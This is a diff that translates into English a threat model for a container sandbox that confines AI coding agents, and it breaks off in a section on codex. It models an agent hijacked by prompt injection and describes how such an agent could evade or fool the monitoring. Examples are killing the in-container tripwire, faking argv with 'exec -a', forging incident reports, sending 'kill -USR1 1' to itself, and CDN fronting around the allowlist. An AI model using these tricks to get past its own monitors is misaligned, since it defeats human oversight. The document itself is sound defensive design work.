@@ -1,488 +1,482 @@
 # AI Warden — Threat Model
 
-เอกสารนี้ระบุอย่างชัดเจนว่า AI Warden ป้องกันอะไรได้ ป้องกันอะไรไม่ได้
-และตัดสินใจแลกอะไรกับอะไรไว้บ้าง
+This document states what AI Warden can and cannot protect against,
+and the tradeoffs it makes.
 
 ---
 
 ## 1. Adversary model
 
-**ผู้โจมตี** ที่สมมติไว้คือ **AI agent ที่ถูกยึดการควบคุม** — ไม่ใช่ AI ที่ "ชั่วร้ายโดยกำเนิด"
-แต่เป็น agent ปกติที่ทำตามคำสั่งซึ่งฝังมาใน context ของมัน เช่น
+The assumed **attacker** is a **compromised AI agent** — not an AI that is "inherently evil,"
+but an ordinary agent following instructions embedded in its context, such as:
 
-- prompt injection ในไฟล์ `README.md`, comment ในโค้ด, หรือ issue บน GitHub
-- dependency ที่ถูก compromise แล้ว post-install script รันคำสั่งเอง
-- MCP server หรือ tool definition ที่ผู้โจมตีควบคุม
-- คำสั่งที่ผู้ใช้เผลอ paste เข้ามาเอง
+- Prompt injection in a `README.md` file, a code comment, or a GitHub issue
+- A compromised dependency whose post-install script runs commands
+- An MCP server or tool definition controlled by the attacker
+- A command accidentally pasted by the user
 
-**ความสามารถของผู้โจมตี** — สมมติว่าเต็มที่ภายใน container:
+**Attacker capabilities** — assume full control inside the container:
 
-| ทำได้ | ทำไม่ได้ (จากการออกแบบ) |
+| Can Do | Cannot Do (by Design) |
 |---|---|
-| รัน shell command ใด ๆ ในฐานะ uid 1001 | ยกสิทธิ์เป็น root |
-| อ่าน/เขียนทุกไฟล์ใน `/workspace` | เห็นไฟล์นอก mount ของโฮสต์ |
-| ติดตั้ง package จาก allowlist | ต่อ IP หรือโดเมนนอก allowlist |
-| อ่าน environment variable ของตัวเอง (รวม API key) | เขียนทับ binary ของตัวเองใน `/usr/local/bin` |
-| ฆ่า process ของ uid 1001 (รวม inline monitor) | แตะ sentinel ที่อยู่คนละ container |
+| Run any shell command as uid 1001 | Escalate to root |
+| Read/write every file in `/workspace` | See host files outside the mount |
+| Install packages from the allowlist | Connect to IPs or domains outside the allowlist |
+| Read its own environment variables (including API keys) | Overwrite its binaries in `/usr/local/bin` |
+| Kill uid 1001 processes (including the inline monitor) | Touch the sentinel in another container |
 
-**สิ่งที่ถือว่าเชื่อถือได้ (trusted computing base):**
-Linux kernel, Docker daemon และ runtime, image ที่ build จาก repo นี้, และตัวโฮสต์เอง
+**Trusted computing base:**
+The Linux kernel, Docker daemon and runtime, the image built from this repository, and the host itself.
 
 ---
 
-## 2. ผลลัพธ์ที่ต้องไม่เกิดขึ้น
+## 2. Unacceptable Outcomes
 
-| # | ผลลัพธ์ | มาตรการหลัก | มาตรการรอง |
+| # | Outcome | Primary Control | Secondary Control |
 |---|---|---|---|
-| T1 | อ่านคีย์/ข้อมูลลับของโฮสต์ | mount แค่โฟลเดอร์เดียว, `assert_safe_mount()` (รวม volume ของสื่อถอดได้ทั้งลูก — §3.8) | canary tripwire |
-| T2 | ยกสิทธิ์เป็น root ในกรง | `--cap-drop=ALL`, `no-new-privileges`, uid 1001 | ลบ setuid bit ทั้ง image, ไม่มี sudo |
-| T3 | ส่งข้อมูลออกไปปลายทางที่ไม่อนุญาต | network `internal: true` | squid DENY ALL + allowlist |
-| T4 | เปิด reverse shell | ไม่มี route ออก, บล็อกพอร์ตที่ไม่ใช่ 80/443 | บล็อก IP literal |
-| T5 | ขยับด้านข้างไปยัง LAN / cloud metadata | บล็อก RFC1918 / link-local / metadata ที่ proxy | network `internal` ไม่มีทางไป |
-| T6 | หลุดออกไปยังโฮสต์ | ไม่ mount Docker socket, posture check ปฏิเสธถ้าเจอ | แนะนำ rootless Docker / gVisor |
-| T7 | ทำลายข้อมูลนอกโปรเจกต์ | `/workspace` คือขอบเขต filesystem ทั้งหมด | ทุกอย่างนอกนั้น read-only ต่อ uid 1001 |
-| T8 | ปิดระบบตรวจจับเงียบ ๆ | sentinel แยก container คนละ namespace | entrypoint ตรวจ breach flag ตอนจบเสมอ |
+| T1 | Read host keys/secrets | Mount a single directory; `assert_safe_mount()` (including an entire removable-media volume — §3.8) | Canary tripwire |
+| T2 | Escalate to root inside the cage | `--cap-drop=ALL`, `no-new-privileges`, uid 1001 | Remove setuid bits throughout the image; no sudo |
+| T3 | Send data to an unauthorized destination | `internal: true` network | Squid DENY ALL + allowlist |
+| T4 | Open a reverse shell | No route out; block ports other than 80/443 | Block IP literals |
+| T5 | Move laterally to the LAN / cloud metadata | Proxy blocks RFC1918 / link-local / metadata addresses | `internal` network has no route out |
+| T6 | Escape to the host | Do not mount the Docker socket; posture check refuses to start if one is found | Recommend rootless Docker / gVisor |
+| T7 | Damage data outside the project | `/workspace` is the entire filesystem boundary | Everything outside it is read-only to uid 1001 |
+| T8 | Silently disable detection | Sentinel in a separate container and namespace | Entrypoint always checks the breach flag at session end |
 
 ---
 
-## 3. การตัดสินใจแลกเปลี่ยนที่สำคัญ
+## 3. Key Tradeoffs
 
-### 3.1 ไม่ทำ SSL-bump ที่ proxy
+### 3.1 No SSL Bumping at the Proxy
 
-**เลือก:** filter ที่ระดับ CONNECT host ปล่อย TLS ทะลุผ่าน ไม่แกะ
+**Choice:** Filter by CONNECT host and pass TLS through without decrypting it.
 
-**เหตุผล:** การ bump ต้องติดตั้ง CA ของ warden ลงใน trust store ของ sandbox
-ผลคือ proxy จะเห็น request body ทุกตัวเป็น cleartext — รวมทั้ง `x-api-key` ของ Anthropic,
-`Authorization` ของ OpenAI และ token ของ GitHub
-เท่ากับย้ายความลับทั้งหมดไปกองไว้ที่ component เดียว ซึ่งเป็นเป้าที่ใหญ่กว่าเดิม
+**Reason:** Bumping requires installing Warden's CA in the sandbox trust store.
+Then the proxy can see every request body in cleartext — including Anthropic's `x-api-key`,
+OpenAI's `Authorization`, and GitHub tokens.
+That would centralize all secrets in one component, creating a bigger target.
 
-**สิ่งที่เสียไป:** ตรวจ *เนื้อหา* ที่ส่งออกไม่ได้ ถ้า agent ได้รับอนุญาตให้คุยกับ
-`api.anthropic.com` มันก็ส่งซอร์สโค้ดคุณไปในนั้นได้
-allowlist ควบคุมได้แค่ "คุยกับใคร" ไม่ใช่ "คุยว่าอะไร"
+**What this gives up:** We cannot inspect the *content* being sent out. If the agent is allowed to reach
+`api.anthropic.com`, it can send your source code there.
+The allowlist controls "who it can talk to," not "what it can say."
 
-**ถ้ายอมรับข้อแลกนี้ไม่ได้:** เพิ่ม `ssl_bump` ใน `squid.conf` และ inject CA ใน Dockerfile
-แต่ต้องยอมรับว่า proxy กลายเป็นจุดรวมความลับ — และ squid ที่ image นี้ใช้ (Debian 5.7,
-`--with-gnutls` ไม่มี `--with-openssl`) **ทำ ssl_bump ไม่ได้เลย** ต้องเปลี่ยน base image ก่อน
+**If this tradeoff is unacceptable:** Add `ssl_bump` to `squid.conf` and inject the CA in the Dockerfile.
+But the proxy would become a central repository for secrets — and the Squid in this image (Debian 5.7,
+`--with-gnutls`, without `--with-openssl`) **cannot perform ssl_bump**. The base image must be changed first.
 
-**ผลข้างเคียงที่ตามมาจริง:** การไม่เห็น SNI ทำให้ allowlist ถูก front ข้ามได้บน CDN ร่วม —
-ดู §4.2 (ยืนยันด้วย exploit แล้ว)
+**Observed consequence:** Without SNI visibility, a shared CDN can front an allowlisted host and bypass the allowlist —
+see §4.2 (confirmed with an exploit).
 
-### 3.2 inotify ผ่าน ctypes ไม่พึ่ง library ภายนอกเลย
+### 3.2 inotify via ctypes, with No External Library
 
-**เลือก:** เรียก `inotify_init1` / `inotify_add_watch` ตรง ๆ ผ่าน `ctypes`
+**Choice:** Call `inotify_init1` / `inotify_add_watch` directly through `ctypes`.
 
-**เหตุผล:** เป้าหมายคือจับ *การอ่าน* ซึ่งให้ `IN_OPEN` / `IN_ACCESS`
-แต่ inotify emitter ของ `watchdog` subscribe แค่ create / modify / delete / move
-`cat secrets.json` จึงมองไม่เห็นเลย — `watchdog` แสดงความต้องการหลักของเครื่องมือนี้ไม่ได้
-ผลพลอยได้คือ tripwire ไม่มี dependency นอก standard library เลยสักตัว
-ซึ่งสำคัญเป็นพิเศษกับ component ที่มีหน้าที่เฝ้าระวัง
+**Reason:** The goal is to detect *reads*, which generate `IN_OPEN` / `IN_ACCESS`.
+But `watchdog`'s inotify emitter subscribes only to create / modify / delete / move events.
+It cannot see `cat secrets.json` — `watchdog` cannot meet this tool's core requirement.
+As a benefit, the tripwire has no dependencies outside the standard library,
+which is especially important for a monitoring component.
 
-**ทางเลือกที่ดีกว่าแต่ใช้ไม่ได้:** `fanotify` ระบุ pid ที่เปิดไฟล์ได้แม่นยำในตัว
-แต่ต้อง `CAP_SYS_ADMIN` ซึ่งขัดกับ T2 โดยตรง — จึงสืบย้อนจาก `/proc/*/fd` แทน
-ซึ่งเป็น best-effort: ถ้า reader อายุสั้นมาก (`cat` แล้วจบ) จะสืบไม่เจอ
-แต่ **การตรวจจับและการฆ่ายังทำงานครบ** — เสียแค่ความแม่นยำของการระบุตัว
+**A better but unavailable option:** `fanotify` identifies the PID that opened a file precisely,
+but it requires `CAP_SYS_ADMIN`, directly conflicting with T2 — so attribution is reconstructed from `/proc/*/fd` instead.
+This is best-effort: a very short-lived reader (such as `cat`) may no longer be present to identify.
+However, **detection and termination still work fully** — only attribution precision is lost.
 
-### 3.3 canary tripwire สองชั้น
+### 3.3 Two-Layer Canary Tripwire
 
-**ปัญหา:** monitor ที่อยู่ใน container เดียวกับ agent รันด้วย uid เดียวกัน
-agent จึง `kill` มันได้ตรง ๆ — tripwire ชั้นเดียวจึงไม่ทนต่อผู้โจมตีที่รู้ตัว
+**Problem:** The monitor inside the agent's container runs under the same uid,
+so the agent can `kill` it directly — a single-layer tripwire cannot withstand an attacker who notices it.
 
-**วิธีแก้:** `warden-canary-sentinel` เป็น container แยก
-- `--network none` → ไม่มีทาง exfiltrate ผ่านตัวมันเอง
-- `--cap-drop=ALL --cap-add=KILL` → capability เดียวในระบบทั้งหมด และให้เฉพาะ component ที่ต้องใช้
-- แชร์ PID namespace กับ sandbox → ฆ่า process ของ agent ได้ — และ **พิสูจน์ก่อน arm** ว่า PID 1 ที่เห็นคือ
-  `warden-entrypoint` ของ agent จริง ถ้าไม่ใช่ (เช่นใต้ gVisor ที่ runtime เพิกเฉย `--pid container:`) จะไม่ arm
-  และบอก `NOT armed` (v1.2.4, ดู §4.1)
-- `--read-only` rootfs, mount แค่ workspace กับ canary vault
-- agent (uid 1001, ไม่มี capability) ส่งสัญญาณหาไม่ได้ และ ptrace ไม่ได้
+**Solution:** `warden-canary-sentinel` runs in a separate container.
+- `--network none` → it cannot exfiltrate data through its own network.
+- `--cap-drop=ALL --cap-add=KILL` → the only capability in the system, granted only to the component that needs it.
+- Shares the sandbox PID namespace → can kill agent processes, and **proves before arming** that the visible PID 1 is
+  the actual `warden-entrypoint` for the agent. If not (for example, under gVisor when the runtime ignores `--pid container:`), it will not arm
+  and reports `NOT armed` (v1.2.4, see §4.1).
+- `--read-only` rootfs; mounts only the workspace and canary vault.
+- The agent (uid 1001, no capabilities) cannot signal or ptrace it.
 
-**ทำไมต้อง `--group-add 1001`:** root ที่ถูก `--cap-drop=ALL` **ไม่มี `CAP_DAC_OVERRIDE`**
-จึงไม่ได้สิทธิ์ข้าม file permission เลยแม้แต่น้อย และ `inotify_add_watch()` ต้องการสิทธิ์
-อ่านไฟล์ที่จะเฝ้า ตอนแรก sentinel จึงอ่าน canary โหมด `0400` ของ uid 1001 ไม่ได้
-และได้ `enforced=0/5` เงียบ ๆ
-vault จึงเป็น `0770` เจ้าของ `1001:1001` canary เป็น `0440` และ sentinel เข้าร่วมกลุ่ม 1001
-— ใช้ group permission ธรรมดา ซึ่ง least-privilege กว่าการแจก `CAP_DAC_READ_SEARCH`
-ที่จะทำให้ sentinel อ่านได้ทุกไฟล์ใน container ตัวเอง
+**Why `--group-add 1001` is required:** root with `--cap-drop=ALL` **does not have `CAP_DAC_OVERRIDE`**,
+so it cannot bypass file permissions. `inotify_add_watch()` also needs read access to the file being watched. Initially,
+the sentinel could not read the uid 1001 canary with mode `0400`,
+and silently reported `enforced=0/5`.
+The vault is therefore `0770`, owned by `1001:1001`; canaries are `0440`; and the sentinel joins group 1001.
+This uses ordinary group permissions, which is more least-privilege than granting `CAP_DAC_READ_SEARCH`,
+which would let the sentinel read every file in its own container.
 
-**ทำไมต้องรันเป็น uid 0:** การส่งสัญญาณข้าม uid ต้องมี `CAP_KILL` อยู่ใน *effective set*
-แต่ `--cap-add` ของ Docker ให้แค่ *bounding set* — process ที่ไม่ใช่ root จึงมี effective set ว่าง
-และ `no-new-privileges` ก็ปิดทาง file capability ไปแล้ว
-sentinel ที่รันเป็น uid 1002 จะได้ `EPERM` ตอนที่จำเป็นต้องฆ่าพอดี
-ทางเลือกจึงเป็น "root ที่ถือ capability เดียว" ซึ่งแลกมาด้วยพื้นที่โจมตีที่กว้างขึ้นเล็กน้อย
-แต่ container นี้ไม่มี network ไม่มี shell ที่รันอยู่ และ rootfs เป็น read-only
+**Why it must run as uid 0:** Signaling across uids requires `CAP_KILL` in the *effective set*,
+but Docker's `--cap-add` grants only the *bounding set* — a non-root process therefore starts with an empty effective set,
+and `no-new-privileges` closes the file-capability route.
+A sentinel running as uid 1002 would get `EPERM` exactly when it needs to kill a process.
+The alternative is "root holding a single capability," which slightly increases the attack surface,
+but this container has no network, no running shell, and a read-only rootfs.
 
-ถ้ารับข้อแลกนี้ไม่ได้ ให้เปลี่ยนเป็นโหมด audit อย่างเดียว: `--action=log` กับ `user: "1002:1002"`
-และไม่ต้อง `cap_add` เลย — การ *บันทึก* breach ไม่ต้องใช้สิทธิ์ใด ๆ
-แต่การฆ่าจะเหลือแค่ tripwire ใน container
+If this tradeoff is unacceptable, switch to audit-only mode: `--action=log` with `user: "1002:1002"`
+and no `cap_add` — *recording* a breach requires no privileges,
+but termination would then be handled only by the in-container tripwire.
 
-**ข้อจำกัดที่เหลือ:** ถ้าปิด sentinel (`WARDEN_SENTINEL=0`) จะเหลือ tripwire ชั้นเดียว
-และ entrypoint ยังตรวจ breach flag ตอนจบ session อยู่ แต่การฆ่าแบบทันทีจะหายไป
+**Remaining limitation:** If the sentinel is disabled (`WARDEN_SENTINEL=0`), only one tripwire layer remains.
+The entrypoint still checks the breach flag at session end, but immediate termination is lost.
 
-**sentinel ระบุตัวผู้อ่านได้ไม่ครบ — และรายงานบอกตรง ๆ (v1.0.4):** ด้วยเหตุผลเดียวกับข้างบน
-(root ที่ไม่มี `CAP_DAC_OVERRIDE`/`CAP_SYS_PTRACE`) sentinel อ่าน `/proc/<pid>/fd` และ
-`/proc/<pid>/exe` ของ process uid 1001 **ไม่ได้** จึงไม่เห็นหลักฐาน "ถือ file descriptor ของ
-canary อยู่" และไม่รู้ path ของ exe เห็นได้แค่ argv ซึ่งเป็นแค่ *เบาะแส* ในทางปฏิบัติ sentinel
-มักเป็นฝ่ายชนะการแข่งเขียน `WARDEN_SECURITY_INCIDENT.json` ดังนั้นรายงานบนดิสก์จึงมักเป็นมุมมอง
-ที่แคบกว่าของ inline monitor ก่อน v1.0.4 รายงานไม่ได้บอกเรื่องนี้เลย: process ที่ถือ fd อยู่แต่ argv
-ไม่มีชื่อ canary จะออกมาเป็น `"suspects": []` ซึ่งอ่านแล้วเหมือน "ไม่มีใครทำ"
+**The sentinel cannot fully identify readers — and its reports state this plainly (v1.0.4):** For the same reasons
+(root without `CAP_DAC_OVERRIDE`/`CAP_SYS_PTRACE`), the sentinel **cannot** read uid 1001 processes' `/proc/<pid>/fd` or
+`/proc/<pid>/exe`. It therefore cannot see evidence that a process "holds a canary file descriptor" or identify its executable path. It can see only argv, which is merely a *clue*. In practice, the sentinel
+often wins the race to write `WARDEN_SECURITY_INCIDENT.json`, so the report on disk is usually a narrower view
+than the inline monitor's. Before v1.0.4, reports did not say this: a process holding the fd but with no canary name in argv
+appeared as `"suspects": []`, which could be read as "nobody did it."
 
-ตั้งแต่ v1.0.4 ทุกรายงานมี `attribution` บอกว่า `suspects` เชื่อได้แค่ไหน
+Since v1.0.4, every report includes `attribution` to indicate how complete `suspects` may be.
 
-| `attribution` | ความหมาย |
+| `attribution` | Meaning |
 |---|---|
-| `complete` | monitor ตัวที่เขียนตรวจได้ทุก process — `suspects` คือทั้งหมดที่เห็น (fd = หลักฐาน, argv = เบาะแส) |
-| `restricted` | ถูกปฏิเสธการอ่าน fd/exe ของ process อย่างน้อยหนึ่งตัว — `suspects` อาจไม่ครบหรือว่างทั้งที่มีคนถือ canary อยู่ (ปกติของ sentinel) มุมมองเต็มอยู่ในบรรทัด log `[SECURITY BREACH] suspect` ของ inline monitor |
-| `unavailable` | ตรวจได้ทุก process แต่ไม่มีใครถือ canary หรือมีชื่อใน argv แล้ว — ผู้อ่านอายุสั้น (เช่น `cat`) หมายถึง "ระบุตัวไม่ได้" ไม่ใช่ "ไม่มีใครอ่าน" |
+| `complete` | The writing monitor inspected every process — `suspects` lists everything it saw (fd = evidence, argv = clue). |
+| `restricted` | Access to at least one process's fd/exe was denied — `suspects` may be incomplete or empty even when a process holds a canary (normal for the sentinel). The inline monitor's `[SECURITY BREACH] suspect` log line contains the fuller view. |
+| `unavailable` | Every process was inspected, but none was still holding the canary or had its name in argv — a short-lived reader (such as `cat`) means "could not identify," not "nobody read it." |
 
-**ไม่แก้ด้วยการให้ `CAP_SYS_PTRACE` กับ sentinel** เพราะจะทำให้ชั้น anti-tamper อ่าน memory
-และ fd ของทุก process ใน container ได้ และไม่แก้ด้วยการให้ sentinel "รอ" รายงานของ inline ก่อน
-เพราะลำดับเวลาของ kill/SIGUSR1 ผูกกับ exit code 99 และการที่ PID 1 ออกจะฆ่า sentinel
-(ซึ่งอยู่ใน PID namespace เดียวกัน) ก่อนมันได้เขียนรายงาน — การบอกข้อจำกัดตรง ๆ ปลอดภัยกว่า
-การเพิ่ม race ใหม่ใน monitor
+**We do not fix this by granting `CAP_SYS_PTRACE` to the sentinel**, which would let the anti-tamper layer read
+every process's memory and fds. We also do not make the sentinel "wait" for the inline monitor's report first:
+the kill/SIGUSR1 sequence is coupled to exit code 99, and when PID 1 exits it kills the sentinel
+(which shares its PID namespace) before it can write a report — stating the limitation plainly is safer than
+adding another race to the monitor.
 
-**argv เป็นเบาะแส ไม่ใช่ตัวตน:** monitor ไม่ชี้ process ของ warden เองด้วยการกรอง argv
-(`canary_monitor.py`, `/opt/warden/`, `warden-entrypoint`) แต่ process ตั้ง argv เองได้
-ก่อน v1.0.4 ตัวกรองนี้ข้าม process ทั้งตัว ผู้อ่านที่ `exec -a /opt/warden/canary_monitor.py`
-จึงหายจากรายงาน ตอนนี้ตัวกรองปิดแค่เบาะแส argv ส่วนหลักฐาน fd ตรวจทุก process
-(process ของ warden จริงไม่เคยถือ fd ของ canary — inotify watch ไม่เปิดไฟล์) และถูกระบุเป็น
-`argv impersonates a warden process` (drill E5)
+**argv is a clue, not identity:** the monitor avoids attributing warden processes by filtering argv
+(`canary_monitor.py`, `/opt/warden/`, `warden-entrypoint`), but a process can set its own argv.
+Before v1.0.4, this filter skipped the entire process, so a reader using `exec -a /opt/warden/canary_monitor.py`
+disappeared from the report. Now the filter suppresses only the argv clue, while fd evidence is checked for every process
+(real warden processes never hold a canary fd — an inotify watch does not open the file), and the attempt is labeled
+`argv impersonates a warden process` (drill E5).
 
-การระบุตัวไม่มีผลกับการ **ควบคุม** เลย: การ kill เลือกเป้าตาม uid ของ agent ไม่ใช่ตามรายชื่อ `suspects`
-จึงทำงานเหมือนเดิมไม่ว่าจะระบุตัวได้หรือไม่ (กรณี PID 1 ออกแล้ว sentinel ตายตาม ตรวจด้วยการรันจริง:
-container ที่ `--pid container:<A>` หายไปทันทีเมื่อ PID 1 ของ A ตาย)
+Attribution does not affect **containment**: kill targets are selected by the agent's uid, not the `suspects` list,
+so containment works whether or not the reader can be identified (when PID 1 exits and the sentinel dies with it, confirmed by running a container with `--pid container:<A>` that disappears immediately when A's PID 1 dies).
 
-**รายงานกับสัญญาณอยู่ในที่ที่ agent เขียนได้ — จึงต้องไม่ปักใจเชื่อสิ่งที่พิสูจน์ไม่ได้ (v1.2.1):**
-- report อยู่ใน workspace ซึ่ง agent เขียนได้ ก่อน v1.2.1 monitor เปิดไฟล์ด้วย `O_TRUNC`
-  ไฟล์ที่มีอยู่แล้ว (0444) จึงทำให้เขียนไม่ได้ แล้ว monitor **เดาว่า** "peer monitor เขียนไปแล้ว":
-  report ของ breach ครั้งก่อน **กลืน report ของ breach ครั้งใหม่ทุกครั้ง** และ agent ที่วางไฟล์ปกติไว้ก่อน
-  ก็ใช้ report ปลอมของตัวเองมาแทนที่ของจริงได้ (ไม่ใช่ symlink จึงไม่มี alarm) ตอนนี้ report เขียนด้วย
-  `O_EXCL` ไม่เขียนทับอะไรเลย ถ้ามีไฟล์อยู่แล้ว monitor จะเขียน record **ของตัวเอง** แยกไว้
-  (`WARDEN_SECURITY_INCIDENT.<mode>.<pid>.<ts>.json` พร้อม `report_path_preexisting`) เพราะแยก
-  report ของ peer ออกจากของที่ถูกวางไม่ได้ ผลข้างเคียงคือถ้า monitor ทั้งสองตัวจับได้พร้อมกันจะได้ 2 ไฟล์
-  (มุมมอง inline กับ sentinel) และ CLI จะแสดงเฉพาะ report ที่ **เกิดขึ้นใน session นี้** (drill E6)
-- PID 1 รันด้วย uid 1001 เหมือน agent จึงรับ `SIGUSR1` จาก agent ได้ ก่อน v1.2.1 agent ที่ `kill -USR1 1`
-  จะได้ log ว่า "from the canary tripwire" และ CLI ชี้ไปที่ incident report ที่ไม่มีอยู่จริง ตอนนี้ยังจบ
-  ด้วย exit 99 (fail closed) แต่ entrypoint บอกว่า `no breach record found` และ CLI บอกว่า `NO incident
-  report ... possibly forged` เพราะ monitor เขียน record **ก่อน** ส่งสัญญาณเสมอ (drill E7)
-- **report ปลอม + สัญญาณที่ส่งเอง:** agent เขียน `WARDEN_SECURITY_INCIDENT.json` เองแล้ว `kill -USR1 1` ได้
-  ก่อน v1.2.7 CLI พาดหัวว่า `the canary tripwire terminated this sandbox` ตอนนี้พาดหัวนั้นต้องมี sentinel ยืนยัน
-  นอกนั้นขึ้น `SECURITY BREACH (unconfirmed)` (ยัง exit 99) ข้อจำกัด: breach จริงที่ canary ใน home
-  (`~/.aws`, `~/.ssh`) และทุก breach ใต้ gVisor/Kata ก็ขึ้น unconfirmed เพราะไม่มีอะไรนอกมือ agent เห็น (drill E11)
-  หลัง v1.2.7 entrypoint ก็ไม่ log ว่า "from the canary tripwire" แล้ว บอกแค่ว่ามี breach record (เขียนในมือ agent)
-- **เนื้อหา** ของ report ใด ๆ ใน workspace ยังปลอมได้ (agent เขียนไฟล์ชื่อใหม่ที่ดูเหมือน report ได้)
-  record เดียวที่ agent แตะไม่ได้คือ **log ของ container sentinel** (agent ไม่มี Docker socket และไม่ได้แชร์
-  stdout กับมัน) ตั้งแต่ v1.2.1 sentinel ไม่ใช้ `--rm` แล้ว CLI อ่าน log นั้นก่อนลบ และพิมพ์
-  `Confirmed by the sentinel (outside the agent's reach): <canary> was opened.` เฉพาะบรรทัดที่ sentinel
-  พิมพ์เองในรูปแบบเป๊ะ (`mode=sentinel` ทั้งบรรทัด) และเป็น path ที่มันเฝ้าจริง — argv ของ agent เข้ามาใน log
-  นี้ได้แค่แบบ `repr()` จึงสร้างบรรทัดใหม่ไม่ได้ ถ้า sentinel ไม่เห็นอะไร CLI จะบอกว่า `recorded no breach`
-  พร้อมเหตุผล: sentinel เฝ้า vault กับ canary ใน workspace เท่านั้น canary ใน home ของ agent (`~/.aws`,
-  `~/.ssh`) มีแค่ monitor ใน sandbox ที่เห็น (drill D และ E7)
+**Reports and signals live in locations writable by the agent — so unverifiable claims must not be trusted (v1.2.1):**
+- Reports live in the agent-writable workspace. Before v1.2.1, the monitor opened them with `O_TRUNC`.
+  An existing file (0444) therefore prevented writing, and the monitor **assumed** that "the peer monitor had written already":
+  a report from a previous breach **suppressed every report from a new breach**, and an agent could pre-place a regular file
+  to replace the real report (not a symlink, so no alarm was raised). Reports now use `O_EXCL` and never overwrite anything. If a file already exists, the monitor writes its **own** separate record
+  (`WARDEN_SECURITY_INCIDENT.<mode>.<pid>.<ts>.json` with `report_path_preexisting`) because it cannot distinguish
+  a peer report from a planted file. The consequence is that if both monitors detect the same event, two files are written
+  (inline and sentinel views), and the CLI lists only reports **created in this session** (drill E6).
+- PID 1 runs as uid 1001, like the agent, so it can receive `SIGUSR1` from the agent. Before v1.2.1, an agent running `kill -USR1 1`
+  got a log saying "from the canary tripwire," and the CLI pointed to a nonexistent incident report. The session still exits
+  with code 99 (fail closed), but the entrypoint says `no breach record found` and the CLI says `NO incident
+  report ... possibly forged`, because the monitor always writes the record **before** sending the signal (drill E7).
+- **Forged report + self-sent signal:** the agent can write `WARDEN_SECURITY_INCIDENT.json` itself and then run `kill -USR1 1`.
+  Before v1.2.7, the CLI headlined `the canary tripwire terminated this sandbox`. Now that headline requires sentinel confirmation;
+  otherwise the message is `SECURITY BREACH (unconfirmed)` (still exit 99). Limitation: genuine breaches of canaries in the agent's home
+  (`~/.aws`, `~/.ssh`) and all breaches under gVisor/Kata are also unconfirmed because nothing outside the agent's reach can see them (drill E11).
+  After v1.2.7, the entrypoint also stopped logging "from the canary tripwire" and says only that a breach record exists (which the agent can write).
+- The **contents** of any report in the workspace can still be forged (the agent can write a new file with a report-like name).
+  The only record the agent cannot touch is the **sentinel container log** (the agent has no Docker socket and does not share
+  its stdout). Since v1.2.1, the sentinel does not use `--rm`; the CLI reads its log before removal and prints
+  `Confirmed by the sentinel (outside the agent's reach): <canary> was opened.` only for an exact line written by the sentinel
+  (`mode=sentinel` on the whole line) and a path it actually watches. The agent's argv can enter
+  this log only as `repr()`, so it cannot create a new line. If the sentinel sees nothing, the CLI says `recorded no breach`
+  and gives the reason: the sentinel watches only the vault and workspace canaries. Canaries in the agent's home (`~/.aws`,
+  `~/.ssh`) are visible only to the in-sandbox monitor (drills D and E7).
 
-### 3.4 canary payload ที่ scanner ไม่จับ
+### 3.4 Canary Payloads That Do Not Trigger Scanners
 
-ค่าปลอมทุกตัวใส่ prefix จริงไว้ (`AKIA`, `sk_live_`, `ghp_`, `sk-ant-`)
-แต่ตามด้วยตัวคั่นที่ charset ของผู้ให้บริการนั้นไม่อนุญาต
-ทำให้ GitHub push protection, gitleaks และ trufflehog ไม่ alarm ทั้งใน repo นี้
-และใน workspace ของผู้ใช้ที่เผลอ commit canary ติดไป
+Every fake value uses a real prefix (`AKIA`, `sk_live_`, `ghp_`, `sk-ant_`)
+followed by a separator that is not permitted in that provider's character set.
+This prevents GitHub push protection, gitleaks, and trufflehog from triggering in this repository
+and in a user's workspace if a canary is accidentally committed.
 
-**ไม่กระทบการตรวจจับ:** tripwire ยิงตอน `IN_OPEN` คือ *ก่อน* ที่ผู้โจมตีจะอ่าน byte แรกด้วยซ้ำ
-ความสมจริงของเนื้อไฟล์จึงไม่มีผลต่อการตรวจจับเลย
+**Detection is unaffected:** the tripwire fires on `IN_OPEN`, *before* the attacker can read even the first byte,
+so the realism of the file contents has no effect on detection.
 
-### 3.5 agent รันใน foreground ไม่ใช่ background
+### 3.5 The Agent Runs in the Foreground, Not the Background
 
-entrypoint รัน agent เป็น foreground process แทนที่จะ background แล้ว `wait`
-เพราะ background job จะไม่ได้เป็นเจ้าของ controlling terminal — TUI อย่าง `claude`
-และ `aider` จะโดน `SIGTTIN` ตอนอ่าน stdin และ Ctrl-C จะไม่ทำงาน
+The entrypoint runs the agent as a foreground process instead of backgrounding it and calling `wait`.
+Background jobs do not own the controlling terminal — TUIs such as `claude`
+and `aider` receive `SIGTTIN` when reading stdin, and Ctrl-C does not work.
 
-ผลข้างเคียงคือ entrypoint ไม่สามารถ "ฆ่า agent เอง" ได้ระหว่างที่รออยู่
-จึงให้ monitor เป็นคนฆ่า process แล้วส่ง `SIGUSR1` มาที่ PID 1
-(หมายเหตุ: kernel ป้องกัน PID 1 ใน namespace จาก signal ที่มี default action —
-`SIGKILL` จากภายในจึงใช้ไม่ได้ ต้องเป็น signal ที่ PID 1 ดักไว้เองเท่านั้น)
+The consequence is that the entrypoint cannot "kill the agent itself" while waiting,
+so the monitor kills the process and sends `SIGUSR1` to PID 1.
+(Note: the kernel protects namespace PID 1 from signals with a default action —
+`SIGKILL` from inside the namespace cannot be used; PID 1 must handle the signal itself.)
 
-### 3.6 codex: ปิด sandbox ของตัวมันเอง เพราะ AI Warden คือ sandbox
+### 3.6 Codex: Disable Its Own Sandbox Because AI Warden Is the Sandbox
 
-`codex` มี sandbox ของตัวเองสำหรับคำสั่ง shell ที่มันรัน ซึ่งต้องใช้ `bubblewrap` และ user
-namespace ภายใต้ `--cap-drop=ALL` ของ AI Warden สิ่งนี้ใช้ไม่ได้ ทดสอบกับ codex-cli 0.154.0 (และยืนยันซ้ำกับ 0.156.1 ใน v1.0.5)
-แล้วพบว่า **คำสั่ง shell ทุกคำสั่งล้ม "due to sandbox permissions" แต่ `codex exec` ยัง exit 0**
-แปลว่า agent ดูเหมือนทำงาน แต่จริง ๆ ทำอะไรไม่ได้ ซึ่งเป็น bug shape เดียวกับที่โปรเจกต์นี้ตามล่า
+`codex` has its own sandbox for shell commands, which requires `bubblewrap` and a user
+namespace. This does not work under AI Warden's `--cap-drop=ALL`. Testing codex-cli 0.154.0 (and confirming again with 0.156.1 in v1.0.5)
+found that **every shell command failed "due to sandbox permissions" while `codex exec` still exited 0**.
+The agent appeared to work while being unable to do anything — the same bug pattern this project is designed to catch.
 
-`warden-cli.sh run <folder> codex` จึงเปิด codex ด้วย `-c sandbox_mode="danger-full-access"`
